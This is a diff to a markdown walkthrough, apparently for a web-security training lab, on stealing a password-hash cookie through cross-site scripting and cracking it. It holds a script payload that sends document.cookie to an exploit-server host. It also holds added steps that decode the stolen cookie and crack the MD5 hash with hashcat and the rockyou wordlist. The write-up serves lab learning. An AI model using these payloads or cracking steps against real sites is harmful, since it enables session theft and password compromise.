@@ -172,12 +172,15 @@ This lab stores the user's password hash in a cookie. The lab also contains an X
         ```js
         <script>document.location='//YOUR-EXPLOIT-SERVER-ID.exploit-server.net/'+document.cookie</script>
         ```
-
-
-    10 . Command [explaination](https://www.freecodecamp.org/news/hacking-with-hashcat-a-practical-guide/).
-    ```
-    hashcat -m 0 -a 0 md5.txt wordlist/rockyou.txt
-    ```
+        Using the payload above make sure you check LOGS! Because errors might hint otherwise.
+    6. Copy the cookie and store it in a file.
+        ```sh
+        echo "Y2FybG9zOjI2MzIzYzE2ZDVmNGRhYmZmM2JiMTM2ZjI0NjBhOTQz" | base64 -d | awk -F: '{print $2}' > hash
+        ```
+    7. Command [explaination](https://www.freecodecamp.org/news/hacking-with-hashcat-a-practical-guide/).
+        ```
+        hashcat -m 0 -a 0 hash wordlist/rockyou.txt
+        ```
 
 > NOTE:<br>
 > Brute force attacks generally take way longer than dictionary attacks.<br>
